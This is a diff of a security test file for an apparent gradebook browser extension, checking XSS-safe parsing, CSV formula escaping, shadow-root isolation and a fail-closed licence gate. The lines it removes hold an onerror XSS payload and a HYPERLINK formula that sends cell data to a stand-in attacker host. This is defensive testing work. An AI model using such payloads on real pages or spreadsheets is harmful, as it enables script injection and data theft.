@@ -18,6 +18,12 @@ const code = (f) =>
   read(f)
     .replace(/\/\*[\s\S]*?\*\//g, "")
     .replace(/^\s*\/\/.*$/gm, "");
+const readApp = (f) =>
+  readFileSync(new URL(`../app/${f}`, import.meta.url), "utf8");
+const appCode = (f) =>
+  readApp(f)
+    .replace(/\/\*[\s\S]*?\*\//g, "")
+    .replace(/^\s*\/\/.*$/gm, "");
 
 /* ---------- 1. stored XSS in the gradebook (stripHtml) ---------- */
 
@@ -36,7 +42,6 @@ test("finding 1: no file writes markup it did not write itself (innerHTML allowl
     "copy.innerHTML = COPY_ICON;",
   ];
   for (const f of [
-    "content.js",
     "hook.js",
     "flags-page.js",
     "roster.js",
@@ -101,56 +106,37 @@ test("app/: every shadow root on a Toddle page is closed", () => {
   assert.equal((mount.match(/attachShadow\(/g) || []).length, 1);
 });
 
+/* The gradebook (app/features/gradebook since the rebuild): every rich
+   text from Toddle goes through textFromHtml with the browser's DOMParser,
+   an inert document. Its behaviour, script and handler included, is
+   tested in app/features/gradebook/core.test.ts and parse.test.ts. */
 test("finding 1: Toddle's rich text is read in an inert document", () => {
-  assert.doesNotMatch(code("content.js"), /innerHTML/);
+  const parse = appCode("features/gradebook/parse.ts");
   assert.match(
-    read("content.js"),
-    /GBXCore\.textFromHtml\(s, window\.DOMParser\)/,
+    parse,
+    /const stripHtml = \(s: unknown\) => textFromHtml\(s, Parser\);/,
   );
-  const ctx = { window: {} };
-  runInNewContext(read("gradebook-core.js"), ctx);
-  const C = ctx.window.GBXCore;
-  /* the browser path: a DOMParser, never a live element */
-  let parsed = null;
-  class FakeParser {
-    parseFromString(s, type) {
-      parsed = [s, type];
-      return { body: { textContent: "Level 3" } };
-    }
-  }
-  assert.equal(
-    C.textFromHtml('<img src=x onerror="alert(1)">Level 3', FakeParser),
-    "Level 3",
+  assert.doesNotMatch(parse, /\bstripHtml = [^;]*innerHTML/);
+  assert.match(
+    appCode("features/gradebook/index.tsx"),
+    /parseAssessment\(aid, node, Q\.LG_UIDS, window\.DOMParser\)/,
   );
-  assert.deepEqual(parsed, [
-    '<img src=x onerror="alert(1)">Level 3',
-    "text/html",
-  ]);
-  /* no parser: tags dropped, never markup back */
-  assert.equal(
-    C.textFromHtml('<img src=x onerror="alert(1)">a &amp; b', undefined),
-    "a & b",
-  );
-  assert.equal(C.textFromHtml("plain", undefined), "plain");
-  assert.equal(C.textFromHtml(null, undefined), "");
+  const core = appCode("features/gradebook/core.ts");
+  assert.match(core, /new Parser\(\)\.parseFromString\(s, "text\/html"\)/);
 });
 
 /* ---------- 2. CSV formula injection ---------- */
 
+/* What a cell becomes is tested in app/features/gradebook/core.test.ts
+   (csvCell); here, that every cell of the export goes through it. */
 test("finding 2: a CSV cell never starts a formula", () => {
-  const ctx = { window: {} };
-  runInNewContext(read("gradebook-core.js"), ctx);
-  const cell = ctx.window.GBXCore.csvCell;
-  assert.equal(
-    cell('=HYPERLINK("https://evil.example?"&A1,"Click")'),
-    '"\'=HYPERLINK(""https://evil.example?""&A1,""Click"")"',
+  const c = appCode("features/gradebook/index.tsx");
+  assert.match(c, /rows\.map\(\(r\) => r\.map\(csvCell\)\.join\(","\)\)/);
+  assert.equal((c.match(/\.join\(","\)/g) || []).length, 1);
+  assert.match(
+    appCode("features/gradebook/core.ts"),
+    /if \(\/\^\[=\+\\-@\\t\\r\]\/\.test\(t\)\) t = "'" \+ t;/,
   );
-  for (const v of ["+1+1", "-2+3", "@SUM(A1)", "\t=1", "\r=1"])
-    assert.ok(cell(v).startsWith(`"'`), v);
-  assert.equal(cell("Level 3"), '"Level 3"');
-  assert.equal(cell(7), '"7"');
-  assert.equal(cell(null), '""');
-  assert.match(read("content.js"), /\.map\(window\.GBXCore\.csvCell\)/);
 });
 
 /* ---------- 3. Toddle's sign-in to a foreign host ---------- */
@@ -296,8 +282,10 @@ test("finding 6: query answers travel on a private channel only", () => {
     hook,
     /var port = ev\.ports && ev\.ports\[0\];\s*if \(!port\) return;/,
   );
-  for (const f of ["roster.js", "content.js"]) {
-    const c = code(f);
+  for (const [f, c] of [
+    ["roster.js", code("roster.js")],
+    ["app/toddle/gradebook/bridge.ts", appCode("toddle/gradebook/bridge.ts")],
+  ]) {
     assert.match(c, /new MessageChannel\(\)/, f);
     assert.match(c, /\[channel\.port2\]/, f);
     assert.doesNotMatch(c, /GBX_QUERY_RESULT/, `${f} listens for no broadcast`);
@@ -608,6 +596,7 @@ test("nothing on Toddle's pages renders through a portal, out of its shadow root
   const onToddle = [
     ...walk(new URL("../app/content/", import.meta.url)),
     ...walk(new URL("../app/features/", import.meta.url)),
+    ...walk(new URL("../app/toddle/", import.meta.url)),
   ].filter((u) => /\.tsx?$/.test(u.pathname) && !/\.test\./.test(u.pathname));
   assert.ok(onToddle.length > 3);
   for (const u of onToddle) {
@@ -621,22 +610,71 @@ test("nothing on Toddle's pages renders through a portal, out of its shadow root
 });
 
 test("the gradebook's licence check fails closed, and gates every columns load", () => {
-  const c = read("content.js");
-  const fn = c.slice(
-    c.indexOf("function licensed("),
-    c.indexOf("function openLicencePage("),
+  const gate = appCode("features/gradebook/gate.ts");
+  const fn = gate.slice(
+    gate.indexOf("export function licensed("),
+    gate.indexOf("export function onLicenceChange("),
   );
-  assert.ok(
-    !/!window\.TEELicence\s*\|\|/.test(fn),
-    "no unlock when licence.js is missing",
+  assert.ok(fn.length > 0);
+  assert.ok(!/!\w+\s*\|\|/.test(fn), "no unlock when licence.js is missing");
+  assert.match(
+    fn,
+    /L\.can\(feature\) === true/,
+    "exactly true, nothing truthy",
   );
   assert.match(fn, /catch\s*\{\s*return false;/, "a throw locks, not unlocks");
-  // loadData() sends gbxAssessment: each caller must sit behind licensed()
-  const calls = c.split("loadData(").length - 1;
-  assert.ok(calls >= 4, "loadData's definition and callers were found");
-  const select = c.slice(c.indexOf('E.focus.addEventListener("change"'));
+  // the licence page opens on a person's own action only
+  assert.match(
+    gate,
+    /export function openLicencePage\(trusted: boolean\): void \{\s*if \(!trusted\) return;/,
+  );
+  const c = appCode("features/gradebook/index.tsx");
+  // load() sends gbxAssessment, and checks the licence itself first
+  const load = c.slice(
+    c.indexOf("function load("),
+    c.indexOf("function setData("),
+  );
+  assert.match(load, /if \(!s\.on \|\| !licensed\("columns"\)\) return;/);
   assert.ok(
-    select.indexOf('licensed("columns")') < select.indexOf("loadData("),
+    load.indexOf('licensed("columns")') < load.indexOf('ask("gbxAssessment"'),
+  );
+  assert.equal((c.match(/ask\(/g) || []).length, 1, "one place asks Toddle");
+  // every other caller sits behind licensed() too
+  const calls = c.split("load(").length - 1;
+  assert.ok(calls >= 5, "load's definition and callers were found");
+  const pick = c.slice(c.indexOf("pick(value, trusted, select)"));
+  assert.ok(
+    pick.indexOf('licensed("columns")') < pick.indexOf("load(value)"),
     "picking one assessment checks the licence before loading it",
   );
+  // the handlers pass on whether a person did it, never assume it
+  assert.doesNotMatch(c, /openLicencePage\(true\)/);
+});
+
+/* The gradebook's UI is React in closed shadow roots, mounted by
+   runtime/mount.tsx only; nothing in app/ makes a shadow root of its own,
+   a script element, or an inline handler on Toddle's page. */
+test("app/: no shadow root but mount.tsx's, no script element, no inline handler", async () => {
+  const { readdirSync, statSync } = await import("node:fs");
+  const walk = (u) =>
+    readdirSync(u).flatMap((n) => {
+      const c = new URL(n, u);
+      return statSync(c).isDirectory() ? walk(new URL(`${n}/`, u)) : [c];
+    });
+  const files = walk(new URL("../app/", import.meta.url)).filter(
+    (u) => /\.tsx?$/.test(u.pathname) && !/\.test\./.test(u.pathname),
+  );
+  for (const u of files) {
+    const c = readFileSync(u, "utf8");
+    if (!u.pathname.endsWith("/app/runtime/mount.tsx"))
+      assert.doesNotMatch(c, /attachShadow|\.shadowRoot\b/, u.pathname);
+    assert.doesNotMatch(
+      c,
+      /createElement\(\s*["'`]script|setAttribute\(\s*["'`]on[a-z]+/i,
+      u.pathname,
+    );
+  }
+  /* the gradebook's every piece goes through mountFeature */
+  const g = appCode("features/gradebook/index.tsx");
+  assert.ok((g.match(/mountFeature\(/g) || []).length >= 4);
 });
